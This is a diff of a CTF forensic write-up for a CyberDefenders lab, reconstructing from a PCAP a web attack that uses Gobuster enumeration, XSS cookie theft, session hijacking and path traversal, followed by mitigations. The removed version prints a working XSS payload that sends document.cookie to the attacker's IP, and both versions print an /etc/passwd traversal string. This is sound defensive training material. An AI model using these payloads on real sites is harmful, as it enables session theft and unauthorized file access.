@@ -1,179 +1,129 @@
-# CyberDefenders – RetailBreach Lab
+# CyberDefenders: RetailBreach — CTF Write-up
 
-**Category:** Network Forensics  
-**Difficulty:** Easy  
-**Tools Used:** Wireshark, NetworkMiner, Brim  
-**Focus:** Network Traffic Analysis, Directory Brute-Forcing, Cross-Site Scripting (XSS), Session Hijacking, Path Traversal
+In this challenge, we'll investigate a web application attack involving XSS, session hijacking, and path traversal.
 
-## 1. Lab Overview
+The investigation takes us through several stages of an attack, starting with directory brute-forcing, followed by Cross-Site Scripting (XSS) exploitation, administrator session theft, unauthorized access, and finally path traversal attempts against sensitive system files.
 
-The RetailBreach Lab focuses on investigating a web application compromise through network traffic analysis.
+I'll walk through how I approached each question, the evidence I found in the network traffic, and how I used Wireshark to piece together the attack.
 
-The attacker performs reconnaissance against a retail web application, discovers hidden directories using directory brute-forcing, and exploits a Cross-Site Scripting (XSS) vulnerability to steal an administrator's session cookie.
+Let's get started!
 
-Using the stolen session token, the attacker gains unauthorized access to the application and exploits a path traversal vulnerability to access sensitive system files.
+## Scenario Introduction
 
-The objective is to reconstruct the attacker's activities using PCAP analysis and identify the tools, payloads, session information, and vulnerable application components.
+The challenge revolves around a retail web application that was targeted by an attacker attempting to gain unauthorized access.
 
-## 2. Investigation and Methodology
+The suspicious activity involved directory enumeration, malicious JavaScript injection, administrator session theft, and attempts to access sensitive files through a vulnerable application component.
 
-### Q1. Identify the attacker's IP address
+As security analysts, our task is to investigate the captured network traffic and reconstruct the attacker's activities.
 
-I inspected the captured network traffic using Wireshark and analyzed the source and destination IP addresses of suspicious HTTP requests.
+The challenge provides a PCAP file containing the network activity. We'll primarily use **Wireshark**, **NetworkMiner**, and **Brim** to inspect packets, analyze HTTP requests, and identify the evidence associated with the attack.
 
-The traffic revealed repeated requests originating from an external IP address targeting the retail web application.
+Let's break down the investigation question by question.
 
-**Finding:**
+## The Questions
 
-```text
-111.224.180.128
-```
+### 1. Identifying the attacker's IP address
 
-This address was identified as the attacker's IP address.
+The first question asks us to identify the IP address responsible for the suspicious activity.
 
-### Q2. Identify the directory brute-forcing tool
+I began by examining the captured network traffic in Wireshark and reviewing the source and destination IP addresses associated with suspicious HTTP requests.
 
-The attacker performed directory enumeration to discover hidden paths and resources within the web application.
+By correlating the requests and identifying the source responsible for the attack-related activity, I determined the attacker's IP address.
 
-I examined the HTTP request patterns and User-Agent information in the captured traffic.
+**Finding:** `111.224.180.128`
 
-The requests were consistent with automated directory brute-forcing using Gobuster.
+### 2. Identifying the directory brute-forcing tool
 
-**Finding:**
+Next, I investigated the requests generated during the reconnaissance phase to determine which tool was used to enumerate directories and files.
 
-```text
-gobuster
-```
+By inspecting the HTTP request patterns and the User-Agent header, I identified the tool used for directory brute-forcing.
 
-Gobuster is a directory and file enumeration tool commonly used during web application reconnaissance.
+**Finding:** `Gobuster`
 
-### Q3. Identify the XSS payload
+Gobuster is commonly used to enumerate directories, files, and other resources on web servers during reconnaissance.
 
-Cross-Site Scripting allows an attacker to inject JavaScript into a web application that executes in another user's browser.
+### 3. Identifying the XSS payload
 
-I inspected the HTTP requests and identified a malicious script designed to extract the victim's browser cookies and transmit them to the attacker's server.
+The next step was to investigate the Cross-Site Scripting (XSS) attack.
 
-The payload was:
+I examined the HTTP requests and identified a JavaScript payload designed to extract browser cookies and send them to the attacker's server.
 
-```javascript
-<script>fetch('http://111.224.180.128/' + document.cookie);</script>
-```
+The injected script used the JavaScript Fetch API to transmit cookie information.
 
-The script uses the JavaScript Fetch API to send the browser's cookie information to the attacker's IP address.
+**Finding:** A cookie-exfiltration XSS payload.
 
-**Finding:** The attacker used a cookie-exfiltration XSS payload.
+This indicated that the attacker was attempting to steal session information from a victim's browser.
 
-### Q4. Identify when the administrator first visited the malicious page
+### 4. Identifying the administrator's first visit
 
-To reconstruct the attack timeline, I examined the HTTP traffic associated with the administrator's interaction with the compromised page.
+To understand when the XSS payload was triggered, I examined the HTTP traffic associated with the administrator's interaction with the malicious page.
 
-The injected JavaScript would execute when the administrator visited the page containing the malicious content.
+By correlating the relevant HTTP requests and timestamps, I identified the administrator's first recorded visit to the compromised page.
 
-I correlated the relevant HTTP requests and identified the timestamp of the administrator's first visit.
+**Finding:** `2024-03-29 12:09 UTC`
 
-**Finding:**
+This interaction was significant because the injected JavaScript could execute when the administrator accessed the malicious page.
 
-```text
-2024-03-29 12:09 UTC
-```
+### 5. Identifying the stolen session token
 
-This timestamp represents the first identified administrator interaction with the malicious page.
+After investigating the administrator's interaction with the page, I examined the HTTP requests sent to the attacker's server.
 
-### Q5. Identify the stolen session token
+The traffic revealed the session cookie transmitted as part of the attack.
 
-After the administrator executed the injected JavaScript, the browser transmitted its session cookie to the attacker's server.
+**Finding:** A stolen administrator session token.
 
-I inspected the HTTP requests sent to the attacker's IP address and identified the stolen session token.
+Session tokens allow web applications to maintain authenticated sessions. If an attacker obtains a valid session token, they may be able to impersonate the authenticated user without knowing their password.
 
-**Finding:**
+### 6. Identifying the exploited PHP script
 
-```text
-lqkctf24s9h9lg67teu8uevn3q
-```
+Next, I investigated the HTTP requests to determine which application component was targeted during the attack.
 
-Session tokens are used by web applications to maintain authenticated user sessions.
-
-By stealing the administrator's session token, the attacker could potentially impersonate the administrator without knowing their password.
-
-### Q6. Identify the exploited script
-
-I analyzed the HTTP requests to determine which application component was targeted by the attacker.
-
-The investigation identified the following PHP script:
-
-```text
-log_viewer.php
-```
-
-This script was exploited by the attacker during the web application compromise.
+By examining the request URIs and associated parameters, I identified the PHP script involved in the exploitation.
 
 **Finding:** `log_viewer.php`
 
-### Q7. Identify the path traversal payload
+The script was targeted as part of the attack against the retail web application.
 
-The attacker attempted to access sensitive files outside the intended web application directory.
+### 7. Identifying the path traversal payload
 
-I examined the HTTP request parameters and identified a path traversal payload containing multiple directory traversal sequences.
+The final question focuses on the path traversal attack.
 
-The payload was:
+I examined the HTTP requests and identified a payload containing multiple directory traversal sequences, indicating an attempt to access files outside the application's intended directory.
 
-```text
-../../../../../etc/passwd
-```
+**Finding:** `../../../../../etc/passwd`
 
-The `../` sequences attempt to move up through parent directories until reaching the filesystem root.
+The attacker attempted to access `/etc/passwd`, a Linux system file containing local account information.
 
-The attacker targeted:
+This demonstrated the potential impact of insufficient file path validation within the application.
 
-```text
-/etc/passwd
-```
+## Reconstructing the Attack
 
-This Linux system file contains local account information.
+By correlating the evidence from the PCAP, we can reconstruct the attack sequence:
 
-**Finding:** The attacker used a directory traversal payload to access `/etc/passwd`.
+1. **Reconnaissance:** The attacker targeted the retail web application.
+2. **Directory Enumeration:** Gobuster was used to discover application directories and resources.
+3. **XSS Exploitation:** Malicious JavaScript was injected into the web application.
+4. **Session Theft:** The injected script attempted to extract the administrator's browser cookie.
+5. **Session Hijacking:** The stolen session token was used to facilitate unauthorized access.
+6. **Application Exploitation:** The attacker targeted `log_viewer.php`.
+7. **Path Traversal:** The attacker attempted to access `/etc/passwd` through directory traversal.
 
-## 3. Attack Timeline
+## Security Takeaways
 
-The investigation reveals the following sequence of events:
+This challenge highlights how multiple web application security weaknesses can contribute to a compromise.
 
-1. **Reconnaissance:** The attacker identified the retail web application and began enumerating its accessible resources.
-2. **Directory Enumeration:** Gobuster was used to discover hidden directories and application paths.
-3. **Initial Access / Exploitation:** The attacker exploited an XSS vulnerability by injecting malicious JavaScript.
-4. **Credential Access:** The malicious script extracted the administrator's browser session cookie.
-5. **Session Hijacking:** The attacker obtained the administrator's session token and used it for unauthorized access.
-6. **Application Exploitation:** The attacker targeted the vulnerable `log_viewer.php` script.
-7. **File Access:** A path traversal payload was used to attempt access to `/etc/passwd`.
+- Improper input handling can introduce Cross-Site Scripting vulnerabilities.
+- Insecure session management can expose authenticated users to session hijacking.
+- Directory enumeration can reveal application resources and potential attack surfaces.
+- Insufficient file path validation can expose sensitive system files.
+- Proper access controls, secure cookie configurations, and output encoding are essential for protecting web applications.
 
-## 4. Key Security Findings
+## Conclusion
 
-- Directory enumeration exposed application paths and resources.
-- The web application was vulnerable to Cross-Site Scripting.
-- User-controlled content was not adequately sanitized or encoded.
-- The administrator's session cookie was accessible to injected JavaScript.
-- The application did not adequately protect authenticated sessions.
-- The `log_viewer.php` script was vulnerable to exploitation.
-- Insufficient path validation allowed directory traversal attempts.
+The RetailBreach lab demonstrated how an attacker could chain multiple web application vulnerabilities to gain unauthorized access and attempt to retrieve sensitive system information.
 
-## 5. Recommended Mitigations
+Through HTTP traffic analysis, request inspection, and timestamp correlation, I was able to reconstruct the attack and identify the key indicators associated with directory enumeration, XSS, session theft, and path traversal.
 
-1. Implement context-aware output encoding to prevent XSS.
-2. Sanitize and validate all user-controlled input.
-3. Configure session cookies with `HttpOnly`, `Secure`, and appropriate `SameSite` attributes.
-4. Implement Content Security Policy (CSP).
-5. Regenerate session identifiers after authentication.
-6. Revoke compromised sessions and rotate affected credentials.
-7. Validate file paths and restrict file access to authorized directories.
-8. Apply least-privilege permissions to application processes.
-9. Monitor suspicious directory enumeration and abnormal HTTP requests.
-10. Implement centralized logging and continuous security monitoring.
+The biggest takeaway was how seemingly separate vulnerabilities can work together to create a much larger security risk.
 
-## 6. Conclusion
-
-The RetailBreach investigation demonstrates how multiple web application vulnerabilities can be combined to compromise an organization.
-
-The attacker began with reconnaissance and directory enumeration, followed by XSS exploitation to steal an administrator's session token. The stolen session information enabled unauthorized access, after which the attacker targeted a vulnerable PHP script and attempted to access sensitive system files through path traversal.
-
-This lab highlights the importance of secure input handling, session management, access control, and file path validation.
-
-**Tools used:** Wireshark, NetworkMiner
+Thanks for reading! Happy hunting, and keep learning something new with every CTF.
